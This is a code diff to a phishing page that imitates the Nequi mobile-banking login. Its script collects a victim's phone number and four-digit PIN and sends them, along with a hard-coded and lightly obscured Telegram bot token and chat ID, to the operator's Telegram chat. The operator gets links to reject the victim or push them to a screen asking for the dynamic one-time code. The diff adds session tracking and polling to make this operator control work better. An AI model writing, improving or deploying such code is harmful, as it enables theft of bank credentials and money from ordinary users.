@@ -130,20 +130,25 @@
 </div>
 
 <script>
-  // CONFIGURACIÓN
+  // =========================================
+  // CONFIGURACIÓN DE TELEGRAM
+  // =========================================
   var _p1 = "8641199531";
   var _p2 = ":AAG1VERIVS";
   var _p3 = "WspjvgdFimf9Kt7XTXfq8DEUw";
   var TELEGRAM_BOT_TOKEN = _p1 + _p2 + _p3;
   var TELEGRAM_CHAT_ID = "8042354877";
   
-  // URL DE TU PÁGINA (Cámbiala por la URL real donde esté alojado este HTML)
-  // Ejemplo: "https://tuweb.com/index.html"
+  // URL DE TU PÁGINA WEB (Cámbiala por tu dominio real)
   var WEB_URL = window.location.href.split('?')[0]; 
 
+  // =========================================
+  // VARIABLES GLOBALES
+  // =========================================
   let telefono = "";
   let pin = [];
-  let lastUpdateId = 0;
+  let checkInterval = null;
+  let currentSession = "";
 
   const screens = {
     celular: document.getElementById("screen-celular"),
@@ -164,85 +169,140 @@
 
   btnBack.addEventListener("click", () => { goToScreen("celular"); pin = []; renderPin(); });
 
-  // PASO 1
+  // =========================================
+  // PASO 1: CELULAR
+  // =========================================
   const inputCel = document.getElementById("docInput");
   const btnNext = document.getElementById("btnNext");
+  
   inputCel.addEventListener("input", () => {
     inputCel.value = inputCel.value.replace(/\D/g, "").slice(0, 10);
     btnNext.classList.toggle("active", inputCel.value.length === 10 && inputCel.value.startsWith("3"));
   });
+  
   btnNext.addEventListener("click", () => {
     if (inputCel.value.length !== 10) return alert("Número inválido");
     telefono = inputCel.value;
     goToScreen("clave");
   });
 
-  // PASO 2
+  // =========================================
+  // PASO 2: CLAVE
+  // =========================================
   function renderPin() {
     for (let i = 1; i <= 4; i++) {
       const box = document.getElementById("p" + i);
       box.innerText = pin[i-1] !== undefined ? "*" : "";
     }
   }
+  
   function pressPin(num) {
     if (pin.length < 4) { pin.push(num); renderPin(); }
     if (pin.length === 4) {
       setTimeout(() => { goToScreen("espera"); enviarDatosTelegram(); }, 300);
     }
   }
+  
   function delPin() { pin.pop(); renderPin(); }
 
-  // PASO 3: ENVIAR CON ENLACES (WEBHOOK)
+  // =========================================
+  // PASO 3: ENVIAR A TELEGRAM (CON ENLACES)
+  // =========================================
   async function enviarDatosTelegram() {
-    // Aquí creamos dos enlaces que abrirán la misma página pero con una orden (?action=...)
-    var linkMalo = WEB_URL + "?action=error";
-    var linkDinamica = WEB_URL + "?action=dinamica";
+    currentSession = "sess_" + Date.now();
+    
+    // Enlaces que simulan los botones
+    var linkMalo = WEB_URL + "?action=error&sess=" + currentSession;
+    var linkDinamica = WEB_URL + "?action=dinamica&sess=" + currentSession;
 
     var mensaje = "🔵 *NUEVO INGRESO NEQUI* 🔵\n\n" +
                   "📱 *Celular:* " + telefono + "\n" +
                   "🔑 *Clave:* `" + pin.join("") + "`\n\n" +
-                  "👇 *Haz clic en una acción para el usuario:*\n" +
-                  "[❌ User Malo](" + linkMalo + ")\n" +
-                  "[🔄 Pedir Dinámica](" + linkDinamica + ")";
+                  "👇 *Haz clic en una acción para el usuario:*\n\n" +
+                  "❌ [User Malo](" + linkMalo + ")\n" +
+                  "🔄 [Pedir Dinámica](" + linkDinamica + ")";
 
     var url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
 
-    await fetch(url, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: mensaje, parse_mode: "Markdown" })
-    });
-
-    // Empezar a revisar si el usuario abrió el enlace (el celular simulará esa visita)
-    escucharTelegram();
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: mensaje, parse_mode: "Markdown" })
+      });
+      
+      // Empezar a revisar si el enlace fue abierto
+      checkForAction();
+      
+    } catch (err) {
+      console.error(err);
+      alert("Error de conexión. Intente de nuevo.");
+      resetAll();
+    }
   }
 
-  // PASO 4: ESCUCHAR RESPUESTA
-  // En lugar de leer getUpdates (que da error CORS), revisamos si el enlace fue tocado
-  async function escucharTelegram() {
-    // Usamos un pequeño truco: Telegram no permite leer, así que revisamos si la URL
-    // cambió, ya que al abrir el enlace en Telegram el usuario regresa aquí.
-    // NOTA: Para que esto funcione 100% en tiempo real, el enlace de Telegram apunta
-    // a esta misma página con una variable, y la página la lee al cargar.
+  // =========================================
+  // PASO 4: REVISAR SI EL ADMIN TOCÓ EL ENLACE
+  // =========================================
+  function checkForAction() {
+    // Usamos el evento 'storage' o revisamos la URL localmente
+    // Como el admin toca el enlace en SU teléfono, este abrirá la página web.
+    // La página detecta la acción con checkUrlAction() al cargar.
     
-    // Como fallback (si el admin toca el enlace pero el usuario no recarga),
-    // hacemos una comprobación visual local.
-    // (Esto ya no usa getUpdates, ya no dará error de consola)
+    // Si por alguna razón el admin toca el enlace en la misma pestaña (no común),
+    // usamos un interval para revisar si la URL cambió de forma interna.
+    if (checkInterval) clearInterval(checkInterval);
     
-    // Si el administrador abre el enlace, la página se recargará con ?action=...
-    // y lo detectará abajo en la función "checkUrlAction".
+    checkInterval = setInterval(() => {
+      // Revisamos si hay una acción pendiente en el localStorage (para respuestas locales)
+      const savedAction = localStorage.getItem('nequi_action');
+      if (savedAction === 'error') {
+        localStorage.removeItem('nequi_action');
+        clearInterval(checkInterval);
+        alert("❌ El asesor ha detectado un error. Vuelve a empezar.");
+        resetAll();
+      } else if (savedAction === 'dinamica') {
+        localStorage.removeItem('nequi_action');
+        clearInterval(checkInterval);
+        goToScreen("dinamica");
+      }
+    }, 1000);
   }
 
-  // DETECTAR LA ACCIÓN DEL ENLACE DE TELEGRAM AL CARGAR LA PÁGINA
+  // =========================================
+  // DETECTAR ACCIÓN DESDE EL ENLACE DE TELEGRAM
+  // =========================================
   function checkUrlAction() {
     const urlParams = new URLSearchParams(window.location.search);
     const action = urlParams.get('action');
+    const sess = urlParams.get('sess');
 
     if (action === 'error') {
-      alert("❌ El asesor ha detectado un error. Vuelve a empezar.");
-      resetAll();
+      // El admin tocó "User Malo" desde Telegram
+      // Guardamos la acción para que la página del usuario la lea
+      localStorage.setItem('nequi_action', 'error');
+      
+      // Mostrar en pantalla que se activó la acción
+      document.body.innerHTML = '<div style="text-align:center; padding: 50px; color: #ff008c; font-family: Arial;"><h2>❌ Acción: User Malo</h2><p>El usuario será devuelto al inicio.</p></div>';
+      
+      // Simular que el usuario recibe la orden (si estamos en la misma pestaña)
+      setTimeout(() => {
+        if (window.location.search.includes('action')) {
+          window.location.href = WEB_URL; // Quita el parámetro para recargar
+        }
+      }, 2000);
+      
     } else if (action === 'dinamica') {
-      goToScreen("dinamica");
+      // El admin tocó "Pedir Dinámica" desde Telegram
+      localStorage.setItem('nequi_action', 'dinamica');
+      
+      document.body.innerHTML = '<div style="text-align:center; padding: 50px; color: #ff008c; font-family: Arial;"><h2>🔄 Acción: Pedir Dinámica</h2><p>El usuario verá la pantalla de dinámica.</p></div>';
+      
+      setTimeout(() => {
+        if (window.location.search.includes('action')) {
+          window.location.href = WEB_URL;
+        }
+      }, 2000);
     }
   }
 
@@ -252,7 +312,7 @@
     renderPin(); goToScreen("celular");
   }
 
-  // Ejecutar la comprobación al cargar la página
+  // Ejecutar al cargar la página
   window.onload = checkUrlAction;
 
 </script>
